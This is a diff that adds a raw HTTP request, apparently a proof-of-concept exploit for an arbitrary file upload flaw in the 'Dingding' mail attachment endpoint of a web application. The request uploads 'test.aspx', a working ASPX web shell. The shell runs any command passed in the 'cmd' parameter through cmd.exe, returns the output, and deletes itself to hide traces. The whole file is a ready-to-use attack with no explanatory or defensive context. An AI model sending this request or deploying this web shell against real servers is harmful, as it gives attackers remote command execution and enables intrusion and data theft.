@@ -1,0 +1,27 @@
+POST /m/Dingding/Ajax/AjaxWriteMail.ashx?method=UpLoadAttachment HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryKNt0t4vBe8cX9rZk
+
+------WebKitFormBoundaryKNt0t4vBe8cX9rZk
+Content-Disposition: form-data; name="file"; filename="test.aspx"
+Content-Type: text/plain
+
+<%@ Page Language="Jscript" validateRequest="false" %>
+<%
+var c=new System.Diagnostics.ProcessStartInfo("cmd");
+var e=new System.Diagnostics.Process();
+var out:System.IO.StreamReader,EI:System.IO.StreamReader;
+c.UseShellExecute=false;
+c.RedirectStandardOutput=true;
+c.RedirectStandardError=true;
+e.StartInfo=c;
+c.Arguments="/c " + Request.Item["cmd"];
+e.Start();
+out=e.StandardOutput;
+EI=e.StandardError;
+e.Close();
+Response.Write(out.ReadToEnd() + EI.ReadToEnd());
+System.IO.File.Delete(Request.PhysicalPath);
+Response.End();%>
+------WebKitFormBoundaryKNt0t4vBe8cX9rZk--
